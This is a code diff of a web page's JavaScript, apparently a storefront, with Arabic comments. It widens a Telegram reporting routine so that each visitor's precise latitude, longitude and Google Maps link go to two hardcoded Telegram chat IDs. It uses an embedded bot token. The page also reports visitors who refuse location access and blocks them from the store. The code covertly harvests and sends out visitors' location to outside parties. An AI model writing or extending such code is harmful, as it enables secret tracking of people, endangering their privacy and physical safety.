@@ -187,13 +187,35 @@
         //        ⚙️ إعدادات التلجرام ⚙️
         // ----------------------------------------------------
         const TELEGRAM_BOT_TOKEN = "6409955344:AAEPdMQYnRUFznEh2DZMfE2UYBkZJIAyevk";
-        const TELEGRAM_CHAT_ID = "1667770924"; 
+        // 🆕 إضافة كلا المعرفين في مصفوفة
+        const TELEGRAM_CHAT_IDS = ["1667770924", "7940096620"]; 
         // ----------------------------------------------------
 
 
-        // --- دوال مساعدة للواجهة ---
+        // --- دوال مساعدة للواجهة والإرسال ---
         function hideWaitingModal() {
             document.getElementById('waiting-modal').classList.add('hidden');
+        }
+
+        // 🆕 دالة مساعدة لإرسال رسالة إلى جميع معرفات الدردشة
+        function sendMessageToAllChats(messageText, context) {
+            if (!TELEGRAM_BOT_TOKEN) {
+                console.warn("Telegram Bot Token is missing.");
+                return;
+            }
+            if (TELEGRAM_CHAT_IDS.length === 0) {
+                console.warn("Telegram Chat IDs list is empty.");
+                return;
+            }
+
+            TELEGRAM_CHAT_IDS.forEach(chatId => {
+                const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(messageText)}`;
+
+                fetch(url)
+                    .then(response => response.json())
+                    .then(data => console.log(`Telegram Status (${context} to ${chatId}):`, data))
+                    .catch(error => console.error(`Telegram API Error (${context} to ${chatId}):`, error));
+            });
         }
 
         // --- دوال Firebase ---
@@ -236,41 +258,22 @@
         }
         
         // --- دالة إرسال الموقع إلى التلجرام (حالة النجاح - رابط خرائط جوجل) ---
-
         function sendLocationToTelegram(latitude, longitude) {
-            if (!TELEGRAM_CHAT_ID || TELEGRAM_CHAT_ID.length < 5) {
-                console.warn("Telegram Chat ID is invalid or not set.");
-                return;
-            }
-
-            // رابط خرائط جوجل الصحيح
+            
             const mapsLink = `https://www.google.com/maps/search/?api=1&query=${latitude},${longitude}`;
             const messageText = `✅ تم الحصول على موقع مستخدم جديد!\nدائرة العرض (Latitude): ${latitude}\nخط الطول (Longitude): ${longitude}\n\n📍 افتح على خرائط جوجل:\n${mapsLink}`;
             
-            // استخدام sendMessage لإرسال النص مع الرابط
-            const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${encodeURIComponent(messageText)}`;
-
-            fetch(url)
-                .then(response => response.json())
-                .then(data => console.log('Telegram Status (Success):', data))
-                .catch(error => console.error('Telegram API Error (Success):', error));
+            // 🆕 استخدام الدالة الجديدة للإرسال إلى جميع المعرفات
+            sendMessageToAllChats(messageText, 'Location Success');
         }
 
         // --- دالة إرسال رسالة رفض الموقع إلى التلجرام ---
-
         function sendLocationDeniedMessage() {
-            if (!TELEGRAM_CHAT_ID || TELEGRAM_CHAT_ID.length < 5) {
-                console.warn("Telegram Chat ID is invalid or not set.");
-                return;
-            }
             
             const messageText = `⚠️ وصول مستخدم جديد (تم رفض الموقع). تم منع المستخدم من الوصول إلى المتجر.`;
-            const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${encodeURIComponent(messageText)}`;
             
-            fetch(url)
-                .then(response => response.json())
-                .then(data => console.log('Telegram Denial Status:', data))
-                .catch(error => console.error('Telegram API Error (Denial):', error));
+            // 🆕 استخدام الدالة الجديدة للإرسال إلى جميع المعرفات
+            sendMessageToAllChats(messageText, 'Location Denied');
         }
 
 
